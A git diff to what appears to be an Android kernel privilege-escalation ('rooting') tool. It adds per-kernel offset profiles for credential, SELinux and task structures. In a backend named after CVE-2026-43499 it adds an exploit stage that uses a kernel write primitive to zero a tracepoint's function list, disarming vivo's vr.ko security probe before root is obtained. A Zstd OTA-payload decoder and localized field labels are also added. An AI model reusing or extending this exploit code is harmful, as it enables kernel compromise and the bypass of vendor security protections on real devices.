@@ -1,0 +1,1135 @@
+diff --git a/app/src/main/assets/kernel_profiles/6.6.89-android15-8-gb57af212129c-abogki457297774-4k.conf b/app/src/main/assets/kernel_profiles/6.6.89-android15-8-gb57af212129c-abogki457297774-4k.conf
+new file mode 100644
+index 0000000..57a0015
+--- /dev/null
++++ b/app/src/main/assets/kernel_profiles/6.6.89-android15-8-gb57af212129c-abogki457297774-4k.conf
+@@ -0,0 +1,71 @@
++# LSPrivilege kernel profile: 6.6.89-android15-8-gb57af212129c-abogki457297774-4k (HOCON, self-contained).
++release = "6.6.89-android15-8-gb57af212129c-abogki457297774-4k"
++schema_version = 1
++kernel_major = 6
++recommend_shizuku = 0
++recommend_vr_guard = 1
++kernel_phys_load = 2147483648
++kernel_phys_offset = null
++route {
++  select_stack {
++    waiter_shift = -2
++  }
++}
++fallback {
++  to = "none"
++}
++kernelsnitch {
++  collisions = 4
++  mm_struct_sz = null
++}
++task_struct {
++  prio = 132
++  normal_prio = 140
++  sched_task_group = 840
++  pi_lock = 2316
++  pi_waiters = 2336
++  pi_top_task = 2352
++  pi_blocked_on = 2360
++  pid = 1560
++  tgid = 1564
++  atomic_flags = 1496
++  real_cred = 2072
++  cred = 2080
++  comm = 2096
++  tasks = 1360
++  seccomp = 2280
++}
++cred {
++  copy_size = 136
++  usage_offset = null
++  usage_value = 1
++  caps_offset = 48
++  caps_count = 5
++  caps_value = -1
++  ref_count = null
++  ref0_offset = null
++  ref1_offset = null
++  ref2_offset = null
++  ref3_offset = null
++  ref0_image = null
++  ref1_image = null
++  ref2_image = null
++  ref3_image = null
++}
++offset {
++  init_task = 34660992
++  init_cred = 34735560
++  empty_zero_page = 36687872
++  root_task_group = 36722176
++  selinux_enforcing = 36990696
++  selinux_blob_sizes = 23537288
++  security_hook_heads = 23535440
++  slide_nfulnl_logger = 34611816
++  slide_loggers_0_1 = 34611640
++  slide_boot_id = 37125856
++  vr_sys_exit_tp = 36315360
++  sys_exit_tp_funcs = 36315432
++}
++vr_guard {
++  tracepoint_funcs = 72
++}
+diff --git a/app/src/main/assets/kernel_profiles/index.conf b/app/src/main/assets/kernel_profiles/index.conf
+index 175bc61..13242d2 100644
+--- a/app/src/main/assets/kernel_profiles/index.conf
++++ b/app/src/main/assets/kernel_profiles/index.conf
+@@ -57,6 +57,7 @@ profiles = [
+   { release = "6.6.89-android15-8-g8e4be6b47e40-ab14134548-4k", file = "6.6.89-android15-8-g8e4be6b47e40-ab14134548-4k.conf" }
+   { release = "6.6.89-android15-8-g42db9ecb036b-ab14487600-4k", file = "6.6.89-android15-8-g42db9ecb036b-ab14487600-4k.conf" }
+   { release = "6.6.89-android15-8-gb99b4586a3ee-ab13754593-4k", file = "6.6.89-android15-8-gb99b4586a3ee-ab13754593-4k.conf" }
++  { release = "6.6.89-android15-8-gb57af212129c-abogki457297774-4k", file = "6.6.89-android15-8-gb57af212129c-abogki457297774-4k.conf" }
+   { release = "6.6.89-android15-8-g5a0ffb447c1d-ab13771415-4k", file = "6.6.89-android15-8-g5a0ffb447c1d-ab13771415-4k.conf" }
+   { release = "6.6.89-android15-8-gf4dc45704e54-abogki446052083-4k", file = "6.6.89-android15-8-gf4dc45704e54-abogki446052083-4k.conf" }
+   { release = "6.6.92-android15-8-g3637f4904cf5-ab13944661-4k", file = "6.6.92-android15-8-g3637f4904cf5-ab13944661-4k.conf" }
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt
+index 9a052cb..f840808 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt
+@@ -337,6 +337,7 @@ class AndroidLSPrivilegeRepository(context: Context) : LSPrivilegeRepository {
+                     url = input,
+                     workDir = filesDir,
+                     onLog = onLog,
++                    extractBinary = binary,
+                 )
+                 tempBootFile = extracted.bootFile
+                 tempXblFile = extracted.xblConfigFile
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidProfileConfigController.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidProfileConfigController.kt
+index 91ad38d..81fd75b 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidProfileConfigController.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidProfileConfigController.kt
+@@ -763,7 +763,7 @@ internal class AndroidProfileConfigController(
+                 }
+ 
+                 value is Number -> if (path != "schema_version" && path != "release" &&
+-                    path != "recommend_shizuku"
++                    path != "recommend_shizuku" && path != "recommend_vr_guard"
+                 ) {
+                     val overrideValue = override.getLongAt(path)
+                     leaves += ProfileFieldNode(
+@@ -776,7 +776,7 @@ internal class AndroidProfileConfigController(
+                 }
+ 
+                 value == null -> if (path != "schema_version" && path != "release" &&
+-                    path != "recommend_shizuku"
++                    path != "recommend_shizuku" && path != "recommend_vr_guard"
+                 ) {
+                     leaves += ProfileFieldNode(
+                         path = path,
+@@ -867,7 +867,7 @@ internal class AndroidProfileConfigController(
+         private val OffsetFieldNames = listOf(
+             "init_task", "init_cred", "empty_zero_page", "root_task_group", "selinux_enforcing",
+             "selinux_blob_sizes", "security_hook_heads", "slide_nfulnl_logger", "slide_loggers_0_1",
+-            "slide_boot_id",
++            "slide_boot_id", "sys_exit_tp_funcs", "vr_sys_exit_tp",
+         )
+         private val KernelsnitchFieldNames = listOf("collisions", "mm_struct_sz")
+ 
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/LegacyProfileConverter.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/LegacyProfileConverter.kt
+index cd8c469..ab88790 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/LegacyProfileConverter.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/LegacyProfileConverter.kt
+@@ -45,7 +45,7 @@ internal object LegacyProfileConverter {
+         "init_task", "init_cred",
+         "root_task_group", "selinux_enforcing", "selinux_blob_sizes",
+         "security_hook_heads", "slide_nfulnl_logger", "slide_loggers_0_1",
+-        "slide_boot_id",
++        "slide_boot_id", "sys_exit_tp_funcs", "vr_sys_exit_tp",
+     )
+ 
+     /* Per-route legacy layout codec. Adding a route = add a codec + register it
+@@ -165,6 +165,11 @@ internal object LegacyProfileConverter {
+         val snitch = entry.mutableChild("kernelsnitch")
+         moveKey(structFields, snitch, "kernelsnitch_collisions", "collisions")
+         moveKey(structFields, snitch, "mm_struct_sz", "mm_struct_sz")
++        /* dev-format vr guard layout -> vr_guard { tracepoint_funcs } so the
++         * resolver composes the write target when the single field is absent. */
++        val vrGuard = entry.mutableChild("vr_guard")
++        moveKey(structFields, vrGuard, "vr_tracepoint_funcs", "tracepoint_funcs")
++        if (vrGuard.isEmpty()) entry.remove("vr_guard")
+         if (snitch.isEmpty()) entry.remove("kernelsnitch")
+         if (structFields.isEmpty()) entry.remove("struct_fields")
+     }
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/RunStateCodec.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/RunStateCodec.kt
+index 3d392fa..d86a1fe 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/RunStateCodec.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/RunStateCodec.kt
+@@ -10,7 +10,7 @@ import org.lsposed.lsprivilege.data.RunStateCodec.Steps
+  */
+ object RunStateCodec {
+     /** Every step the native backend reports, in execution order. */
+-    val Steps = listOf("w1a", "w1b", "w2a", "w2b", "w3a", "w3b", "w3c")
++    val Steps = listOf("w1a", "w1b", "w1c", "w2a", "w2b", "w3a", "w3b", "w3c")
+ 
+     const val NotStarted = "not_start"
+     const val InProgress = "in_progress"
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/OtaPayloadExtractor.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/OtaPayloadExtractor.kt
+index 9e26ff3..6a3faf0 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/OtaPayloadExtractor.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/OtaPayloadExtractor.kt
+@@ -24,8 +24,10 @@ object OtaPayloadExtractor {
+     private const val LOCAL_HEADER_PROBE_SIZE = 256
+ 
+     suspend fun extractPartitions(
+-        url: String, workDir: File, onLog: (String) -> Unit
++        url: String, workDir: File, onLog: (String) -> Unit,
++        extractBinary: File? = null,
+     ): ExtractedPartitions {
++        requireNotNull(extractBinary) { "extractBinary is required for REPLACE_ZSTD support" }
+         val reader = HttpRangeReader()
+         val fileLength = reader.fileLength(url) ?: throw IOException("Failed to connect or determine file length from URL")
+         if (fileLength <= 0L) {
+@@ -138,6 +140,20 @@ object OtaPayloadExtractor {
+                                     reportProgress()
+                                 }
+ 
++                                PayloadBinUtils.OP_REPLACE_ZSTD -> {
++                                    val compressed = reader.read(
++                                        url, dataBase + op.dataOffset, op.dataLength.toInt()
++                                    ) ?: throw IOException("Failed to read REPLACE_ZSTD operation for $name at offset ${dataBase + op.dataOffset}")
++                                    val uncompressedSize = op.destExtents.sumOf { it.numBlocks } * blockSize
++                                    val decompressed = ZstdDecoder.decode(
++                                        extractBinary, workDir,
++                                        compressed, uncompressedSize.toInt(),
++                                    )
++                                    writeExtents(raf, decompressed, op.destExtents, blockSize)
++                                    currentDownloadedBytes += op.dataLength
++                                    reportProgress()
++                                }
++
+                                 PayloadBinUtils.OP_REPLACE_BZ -> {
+                                     val compressed = reader.read(
+                                         url, dataBase + op.dataOffset, op.dataLength.toInt()
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/PayloadBinUtils.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/PayloadBinUtils.kt
+index bbbea48..16b4575 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/PayloadBinUtils.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/PayloadBinUtils.kt
+@@ -9,6 +9,7 @@ object PayloadBinUtils {
+     const val HEADER_SIZE = 24 // magic (4), version (8), manifest size (8), signature size (4)
+ 
+     const val OP_REPLACE = 0L
++    const val OP_REPLACE_ZSTD = 14L
+     const val OP_REPLACE_BZ = 1L
+     const val OP_ZERO = 6L
+     const val OP_DISCARD = 7L
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/ZstdDecoder.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/ZstdDecoder.kt
+new file mode 100644
+index 0000000..4f94bb4
+--- /dev/null
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/data/ota/ZstdDecoder.kt
+@@ -0,0 +1,64 @@
++package org.lsposed.lsprivilege.data.ota
++
++import java.io.File
++import java.io.IOException
++import java.util.concurrent.TimeUnit
++
++/**
++ * Zstd decoder for payload `REPLACE_ZSTD` blobs, delegated to the bundled
++ * native extractor (`libextract.so --zstd-decode`): the pure-Java decoders
++ * either reflect `sun.misc.Unsafe`/`java.nio.Buffer.address` from their static
++ * initializers (blocked by hidden-API enforcement on newer Android, which
++ * surfaces as an uncatchable ExceptionInInitializerError and a hard crash) or
++ * require an extra packaged native library. The Rust binary already links the
++ * zstd crate for its own payload support, so this adds nothing to the APK.
++ *
++ * The decompressed size is fully determined by the operation's destination
++ * extents; a mismatch fails closed on either side of the process boundary.
++ */
++object ZstdDecoder {
++
++    fun decode(
++        extractBinary: File,
++        workDir: File,
++        input: ByteArray,
++        expected: Int,
++    ): ByteArray {
++        if (expected == 0) return ByteArray(0)
++        if (!extractBinary.isFile) {
++            throw IOException("missing native extractor: ${extractBinary.absolutePath}")
++        }
++        val inFile = File.createTempFile("priv_zst_in", ".bin", workDir)
++        val outFile = File.createTempFile("priv_zst_out", ".bin", workDir)
++        try {
++            inFile.writeBytes(input)
++            val process = ProcessBuilder(
++                extractBinary.absolutePath, "--zstd-decode",
++                inFile.absolutePath, outFile.absolutePath, expected.toString(),
++            ).redirectErrorStream(true).start()
++            val diagnostics = try {
++                process.inputStream.bufferedReader(Charsets.UTF_8).use { it.readText() }
++            } catch (_: Exception) {
++                ""
++            }
++            val finished = process.waitFor(120, TimeUnit.SECONDS)
++            if (!finished) {
++                process.destroyForcibly()
++                throw IOException("zstd native decode timed out")
++            }
++            if (process.exitValue() != 0) {
++                throw IOException(
++                    "zstd native decode failed (exit=${process.exitValue()}): ${diagnostics.take(200)}"
++                )
++            }
++            val out = outFile.readBytes()
++            if (out.size != expected) {
++                throw IOException("zstd size mismatch: expected $expected, got ${out.size}")
++            }
++            return out
++        } finally {
++            inFile.delete()
++            outFile.delete()
++        }
++    }
++}
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/ui/FieldLabels.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/ui/FieldLabels.kt
+index 088405a..2e2fb81 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/ui/FieldLabels.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/ui/FieldLabels.kt
+@@ -82,6 +82,8 @@ private fun fieldLabelRes(path: String): Int? = when (path) {
+     "offset.slide_boot_id" -> R.string.field_off_slide_boot_id
+     "offset.slide_loggers_0_1" -> R.string.field_off_slide_loggers_0_1
+     "offset.slide_nfulnl_logger" -> R.string.field_off_slide_nfulnl_logger
++    "offset.sys_exit_tp_funcs" -> R.string.field_off_sys_exit_tp_funcs
++    "offset.vr_sys_exit_tp" -> R.string.field_off_vr_sys_exit_tp
+     "route.select_stack.waiter_shift" -> R.string.field_pselect_waiter_shift
+     "fallback.route.select_stack.waiter_shift" -> R.string.field_pselect_waiter_shift
+     "task_struct.atomic_flags" -> R.string.field_task_atomic_flags
+diff --git a/app/src/main/res/values-ar/strings.xml b/app/src/main/res/values-ar/strings.xml
+index 7dff9cd..ab73f98 100644
+--- a/app/src/main/res/values-ar/strings.xml
++++ b/app/src/main/res/values-ar/strings.xml
+@@ -240,6 +240,8 @@
+     <string name="field_off_slide_boot_id">off_slide_boot_id</string>
+     <string name="field_off_slide_loggers_0_1">off_slide_loggers_0_1</string>
+     <string name="field_off_slide_nfulnl_logger">off_slide_nfulnl_logger</string>
++    <string name="field_off_sys_exit_tp_funcs">off_sys_exit_tp_funcs</string>
++    <string name="field_off_vr_sys_exit_tp">off_vr_sys_exit_tp</string>
+     <string name="field_pselect_waiter_shift">pselect_waiter_shift</string>
+     <string name="field_task_atomic_flags">task_atomic_flags</string>
+     <string name="field_task_comm">task_comm</string>
+diff --git a/app/src/main/res/values-es/strings.xml b/app/src/main/res/values-es/strings.xml
+index 801695e..2aa5a8a 100644
+--- a/app/src/main/res/values-es/strings.xml
++++ b/app/src/main/res/values-es/strings.xml
+@@ -238,6 +238,8 @@
+     <string name="field_off_slide_boot_id">off_slide_boot_id</string>
+     <string name="field_off_slide_loggers_0_1">off_slide_loggers_0_1</string>
+     <string name="field_off_slide_nfulnl_logger">off_slide_nfulnl_logger</string>
++    <string name="field_off_sys_exit_tp_funcs">off_sys_exit_tp_funcs</string>
++    <string name="field_off_vr_sys_exit_tp">off_vr_sys_exit_tp</string>
+     <string name="field_pselect_waiter_shift">pselect_waiter_shift</string>
+     <string name="field_task_atomic_flags">task_atomic_flags</string>
+     <string name="field_task_comm">task_comm</string>
+diff --git a/app/src/main/res/values-pt/strings.xml b/app/src/main/res/values-pt/strings.xml
+index a84e216..d4597c3 100644
+--- a/app/src/main/res/values-pt/strings.xml
++++ b/app/src/main/res/values-pt/strings.xml
+@@ -113,6 +113,8 @@
+ <string name="field_off_slide_boot_id">off_slide_boot_id</string>
+ <string name="field_off_slide_loggers_0_1">off_slide_loggers_0_1</string>
+ <string name="field_off_slide_nfulnl_logger">off_slide_nfulnl_logger</string>
++    <string name="field_off_sys_exit_tp_funcs">off_sys_exit_tp_funcs</string>
++    <string name="field_off_vr_sys_exit_tp">off_vr_sys_exit_tp</string>
+ <string name="field_pselect_waiter_shift">pselect_waiter_shift</string>
+ <string name="field_task_atomic_flags">task_atomic_flags</string>
+ <string name="field_task_comm">task_comm</string>
+diff --git a/app/src/main/res/values-zh/strings.xml b/app/src/main/res/values-zh/strings.xml
+index d6fb443..c3e0d3e 100644
+--- a/app/src/main/res/values-zh/strings.xml
++++ b/app/src/main/res/values-zh/strings.xml
+@@ -238,6 +238,8 @@
+     <string name="field_off_slide_boot_id">boot_id 滑移偏移</string>
+     <string name="field_off_slide_loggers_0_1">logger 滑移偏移（0/1）</string>
+     <string name="field_off_slide_nfulnl_logger">nfulnl_logger 滑移偏移</string>
++    <string name="field_off_sys_exit_tp_funcs">VR 探针函数字段（sys_exit，W1c 目标）</string>
++    <string name="field_off_vr_sys_exit_tp">VR 探针结构体（sys_exit）</string>
+     <string name="field_pselect_waiter_shift">pselect waiter 位移</string>
+     <string name="field_task_atomic_flags">原子标志偏移</string>
+     <string name="field_task_comm">进程名偏移</string>
+diff --git a/app/src/main/res/values/strings.xml b/app/src/main/res/values/strings.xml
+index ce7e779..9c829d3 100644
+--- a/app/src/main/res/values/strings.xml
++++ b/app/src/main/res/values/strings.xml
+@@ -238,6 +238,8 @@
+     <string name="field_off_slide_boot_id">off_slide_boot_id</string>
+     <string name="field_off_slide_loggers_0_1">off_slide_loggers_0_1</string>
+     <string name="field_off_slide_nfulnl_logger">off_slide_nfulnl_logger</string>
++    <string name="field_off_sys_exit_tp_funcs">VR tracepoint funcs (sys_exit, W1c target)</string>
++    <string name="field_off_vr_sys_exit_tp">VR tracepoint struct (sys_exit)</string>
+     <string name="field_pselect_waiter_shift">pselect_waiter_shift</string>
+     <string name="field_task_atomic_flags">task_atomic_flags</string>
+     <string name="field_task_comm">task_comm</string>
+diff --git a/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/NativeProfile.kt b/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/NativeProfile.kt
+index b9e98d9..7ffe9ce 100644
+--- a/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/NativeProfile.kt
++++ b/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/NativeProfile.kt
+@@ -203,6 +203,7 @@ data class NativeProfileDocument(
+         "slide_nfulnl_logger" to kernelOffset.slideNfulnlLogger,
+         "slide_loggers_0_1" to kernelOffset.slideLoggers01,
+         "slide_boot_id" to kernelOffset.slideBootId,
++        "sys_exit_tp_funcs" to kernelOffset.sysExitTpFuncs,
+     )
+ 
+     private fun kernelSection(): Section? {
+@@ -400,6 +401,21 @@ data class NativeProfileDocument(
+                     slideNfulnlLogger = vul("offset.slide_nfulnl_logger"),
+                     slideLoggers01 = vul("offset.slide_loggers_0_1"),
+                     slideBootId = vul("offset.slide_boot_id"),
++                    /* Direct single-field transport first; otherwise compose the
++                     * official dev-format pair (offset.vr_sys_exit_tp +
++                     * vr_guard.tracepoint_funcs). Both parts must be non-zero:
++                     * a half-resolved pair must disable the stage, not aim the
++                     * write at the struct base. */
++                    sysExitTpFuncs = run {
++                        val direct = vul("offset.sys_exit_tp_funcs")
++                        if (direct != 0uL) {
++                            direct
++                        } else {
++                            val tp = vul("offset.vr_sys_exit_tp")
++                            val funcs = vul("vr_guard.tracepoint_funcs")
++                            if (tp != 0uL && funcs != 0uL) tp + funcs else 0uL
++                        }
++                    },
+                 ),
+                 kernelPhysLoad = vulOrNull("kernel_phys_load"),
+                 kernelPhysOffset = vulOrNull("kernel_phys_offset"),
+@@ -519,6 +535,8 @@ data class NativeProfileDocument(
+                         "slide_nfulnl_logger" -> offsets.copy(slideNfulnlLogger = raw)
+                         "slide_loggers_0_1" -> offsets.copy(slideLoggers01 = raw)
+                         "slide_boot_id" -> offsets.copy(slideBootId = raw)
++                        "sys_exit_tp_funcs" -> offsets.copy(sysExitTpFuncs = raw)
++                        "vr_sys_exit_tp" -> offsets.copy(vrSysExitTp = raw)
+                         else -> offsets
+                     }
+ 
+@@ -678,6 +696,12 @@ data class KernelOffsetTable(
+     val slideNfulnlLogger: ULong = 0uL,
+     val slideLoggers01: ULong = 0uL,
+     val slideBootId: ULong = 0uL,
++    /** Image offset of __tracepoint_sys_exit->funcs (W1c vr.ko disarm target).
++     * 0 = absent: the app degrades to the per-task W2b tag clear. */
++    val sysExitTpFuncs: ULong = 0uL,
++    /** Official dev-format tracepoint struct base; the wire transports the
++     * composed target, this field only feeds profile round-trips. */
++    val vrSysExitTp: ULong = 0uL,
+ )
+ 
+ data class ExecutionTuning(
+diff --git a/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/profile/ProfileResolver.kt b/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/profile/ProfileResolver.kt
+index 141b5a3..a7d69f0 100644
+--- a/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/profile/ProfileResolver.kt
++++ b/profile-core/src/main/kotlin/org/lsposed/lsprivilege/data/profile/ProfileResolver.kt
+@@ -12,7 +12,10 @@ object ProfileResolver {
+     private val KnownTopLevel = setOf(
+         "release", "schema_version", "kernel_major", "recommend_shizuku",
+         "route", "fallback", "kernelsnitch", "task_struct", "cred", "offset",
+-        "kernel_phys_load", "kernel_phys_offset", "execution",
++        "kernel_phys_load", "execution",
++        /* official dev-format keys: an explicit null means "not provided" and
++         * vr_guard/recommend_vr_guard carry the tracepoint guard layout. */
++        "kernel_phys_offset", "recommend_vr_guard", "vr_guard",
+     )
+     private val RequiredTopLevel = setOf(
+         "release", "schema_version", "kernel_major", "route", "task_struct", "cred", "offset",
+diff --git a/src/core/kernel/runtime_struct_offsets.h b/src/core/kernel/runtime_struct_offsets.h
+index 8bca95a..7baeb0e 100644
+--- a/src/core/kernel/runtime_struct_offsets.h
++++ b/src/core/kernel/runtime_struct_offsets.h
+@@ -102,6 +102,20 @@ namespace lsprivilege::profile {
+             lsprivilege::kernel::SLIDE_SYSCTL_BOOTID_OFF);
+     }
+ 
++    /* W1c target: __tracepoint_sys_exit->funcs. No compile-time fallback —
++     * the offset is kernel-specific (data symbol, disassembly-derived), so a
++     * missing profile field must disable the stage, not guess. */
++    inline uintptr_t sys_exit_tp_funcs_image() {
++        return symbol_image(
++            [](const kernel_offsets &v) { return v.offsets.sys_exit_tp_funcs; }, 0);
++    }
++
++    inline bool sys_exit_tp_funcs_present() {
++        const kernel_offsets *values =
++            lsprivilege::session::g_exploit_session.profile.values();
++        return values && values->offsets.sys_exit_tp_funcs != 0;
++    }
++
+     inline uint32_t fake_task_prio_off() {
+         return symbol_u32([](const kernel_offsets &v) { return v.task.prio; }, 0x94);
+     }
+diff --git a/src/core/profile/binary.cpp b/src/core/profile/binary.cpp
+index 504b206..65f7d95 100644
+--- a/src/core/profile/binary.cpp
++++ b/src/core/profile/binary.cpp
+@@ -107,6 +107,7 @@ namespace lsprivilege::binary_profile {
+             PLAIN("slide_nfulnl_logger", offsets.slide_nfulnl_logger),
+             PLAIN("slide_loggers_0_1", offsets.slide_loggers_0_1),
+             PLAIN("slide_boot_id", offsets.slide_boot_id),
++            PLAIN("sys_exit_tp_funcs", offsets.sys_exit_tp_funcs),
+         };
+ 
+         constexpr Field kKernel[] = {
+diff --git a/src/core/profile/model.h b/src/core/profile/model.h
+index 20abb40..00ec071 100644
+--- a/src/core/profile/model.h
++++ b/src/core/profile/model.h
+@@ -106,6 +106,10 @@ namespace lsprivilege::profile {
+         uint64_t root_task_group = 0, selinux_enforcing = 0;
+         uint64_t selinux_blob_sizes = 0, security_hook_heads = 0;
+         uint64_t slide_nfulnl_logger = 0, slide_loggers_0_1 = 0, slide_boot_id = 0;
++        /* Image offset of __tracepoint_sys_exit->funcs (vr.ko W1c target);
++         * 0 = not provided: the W1c global neutralize is skipped and only the
++         * per-task W2b tag clear protects the child. */
++        uint64_t sys_exit_tp_funcs = 0;
+     };
+ 
+     struct KernelMisc {
+diff --git a/src/core/session/backend/cve_2026_43499_backend.cpp b/src/core/session/backend/cve_2026_43499_backend.cpp
+index 5e92c2d..1a3f72f 100644
+--- a/src/core/session/backend/cve_2026_43499_backend.cpp
++++ b/src/core/session/backend/cve_2026_43499_backend.cpp
+@@ -90,6 +90,75 @@ namespace lsprivilege::session::backend {
+             return verify(context) != 0;
+         }
+ 
++        /* /proc/modules probe (cached): is vivo's vr.ko (or a vr_* module)
++         * loaded? Unreadable /proc/modules assumes loaded. Shared by the W1c
++         * global disarm and the W2b per-task tag clear. */
++        int32_t vr_module_loaded() {
++            static int32_t vr_needed = -1;
++            if (vr_needed >= 0) {
++                return vr_needed;
++            }
++            vr_needed = 1; /* /proc/modules unreadable: assume loaded */
++            if (FILE *m = fopen("/proc/modules", "r")) {
++                auto close_modules = lsprivilege::support::make_scope_exit(
++                    [m]() noexcept { fclose(m); });
++                std::array<char, 256> mod{};
++                vr_needed = 0;
++                while (fgets(mod.data(), static_cast<int32_t>(mod.size()), m)) {
++                    const std::string_view line(mod.data());
++                    /* strncasecmp(mod, "vr", 2): a case-insensitive prefix,
++                     * then the module-name separator. */
++                    const bool vr_prefix =
++                            line.size() >= 2 &&
++                            (line[0] == 'v' || line[0] == 'V') &&
++                            (line[1] == 'r' || line[1] == 'R');
++                    if (vr_prefix && line.size() > 2 &&
++                        (line[2] == ' ' || line[2] == '_')) {
++                        vr_needed = 1;
++                        break;
++                    }
++                }
++                pr_info("vr.ko %s\n", vr_needed
++                        ? "loaded"
++                        : "not loaded");
++            }
++            return vr_needed;
++        }
++
++        /* Stage W1c: globally disarm vr.ko's sys_exit tracepoint probe (Neo11
++         * root.c "Option B", adapted to this write primitive). Zeroing
++         * __tracepoint_sys_exit->funcs returns the tracepoint to its
++         * never-registered state (DEFINE_TRACE_FN initializes .funcs = NULL
++         * and both dispatch paths guard the NULL before the probe loop), so
++         * the kill-on-syscall-exit probe stops firing for every task —
++         * including tasks forked after this stage, which the per-task W2b
++         * detag below cannot cover. One literal-zero leaf write (leaf=1:
++         * {pc=target-8,0,0} single-write layout, same class as the W2b tag
++         * writes; never the W1 page-value layout, which would plant a page
++         * pointer into the field). Field absent or write missed only degrades
++         * to the per-task bypass. Runs once, before any task holds euid 0. */
++        template <class M>
++        void w1c_neutralize_vr(ExploitSession &session) {
++            if (!vr_module_loaded()) {
++                return;
++            }
++            if (!lsprivilege::profile::sys_exit_tp_funcs_present()) {
++                pr_warning("W1c: profile lacks offset.sys_exit_tp_funcs; "
++                           "vr global disarm skipped (per-task tag clear only)\n");
++                return;
++            }
++            const memory::WriteRequest request = memory::WriteRequest::make(
++                session.addresses.data_alias(
++                    lsprivilege::profile::sys_exit_tp_funcs_image()),
++                memory::WriteMode::Zero, 1);
++            if (Cve2026_43499Policy::template attack_write<M>(
++                    session, request, "W1c: vr sys_exit")) {
++                pr_success("vr.ko sys_exit tracepoint disarmed (funcs = NULL) —— vr 已全局拆除\n");
++            } else {
++                pr_warning("W1c write missed; relying on the per-task tag clear —— W1c 写入未命中，仅剩逐任务摘标防护\n");
++            }
++        }
++
+         /* W3 chain retry: park the previous rooted child on its command pipe so the
+          * late-load stage can still start a root shell from it. */
+         void park_retry_child(ExploitSession &session, VictimChain &chain,
+@@ -164,33 +233,7 @@ namespace lsprivilege::session::backend {
+          * ------------------------------------------------------------------ */
+             support::run_state::enter("w2b");
+             {
+-                static int32_t vr_needed = -1;
+-                if (vr_needed < 0) {
+-                    vr_needed = 1; /* /proc/modules unreadable: assume loaded */
+-                    if (FILE *m = fopen("/proc/modules", "r")) {
+-                        auto close_modules = lsprivilege::support::make_scope_exit(
+-                            [m]() noexcept { fclose(m); });
+-                        std::array<char, 256> mod{};
+-                        vr_needed = 0;
+-                        while (fgets(mod.data(), static_cast<int32_t>(mod.size()), m)) {
+-                            const std::string_view line(mod.data());
+-                            /* strncasecmp(mod, "vr", 2): a case-insensitive prefix,
+-                             * then the module-name separator. */
+-                            const bool vr_prefix =
+-                                    line.size() >= 2 &&
+-                                    (line[0] == 'v' || line[0] == 'V') &&
+-                                    (line[1] == 'r' || line[1] == 'R');
+-                            if (vr_prefix && line.size() > 2 &&
+-                                (line[2] == ' ' || line[2] == '_')) {
+-                                vr_needed = 1;
+-                                break;
+-                            }
+-                        }
+-                    }
+-                    pr_info("vr.ko %s\n", vr_needed
+-                            ? "loaded; clearing tags"
+-                            : "not loaded; skipping tag clear");
+-                }
++                const int32_t vr_needed = vr_module_loaded();
+ 
+                 int32_t vr_ok = 1;
+                 if (vr_needed) {
+@@ -521,6 +564,9 @@ namespace lsprivilege::session::backend {
+             case StageResult::Continue:
+                 break;
+         }
++        support::run_state::enter("w1c");
++        w1c_neutralize_vr<M>(session);
++        support::run_state::complete("w1c");
+ 
+         /* W2+W3 as a retryable chain: a missed W3 write or probe can kill the
+          * child, so respawn and redo. */
+diff --git a/src/core/tests/profile_binary_test.cpp b/src/core/tests/profile_binary_test.cpp
+index d3bbbc7..869af85 100644
+--- a/src/core/tests/profile_binary_test.cpp
++++ b/src/core/tests/profile_binary_test.cpp
+@@ -101,6 +101,7 @@ int32_t main(void) {
+     values.credential.caps_value = 0xffffffffffffffffULL;
+     values.offsets.init_task = 0x20dc000;
+     values.offsets.slide_boot_id = 0x2336600;
++    values.offsets.sys_exit_tp_funcs = 0x2aa0c48;
+     values.misc.compact_waiter = 1;
+     values.misc.kernelsnitch_collisions = 4;
+     values.misc.mm_struct_sz = 0x400;
+@@ -123,6 +124,7 @@ int32_t main(void) {
+     assert(parsed.credential.caps_value == 0xffffffffffffffffULL);
+     assert(parsed.offsets.init_task == 0x20dc000);
+     assert(parsed.offsets.slide_boot_id == 0x2336600);
++    assert(parsed.offsets.sys_exit_tp_funcs == 0x2aa0c48);
+     assert(parsed.misc.compact_waiter.value_or(0) == 1);
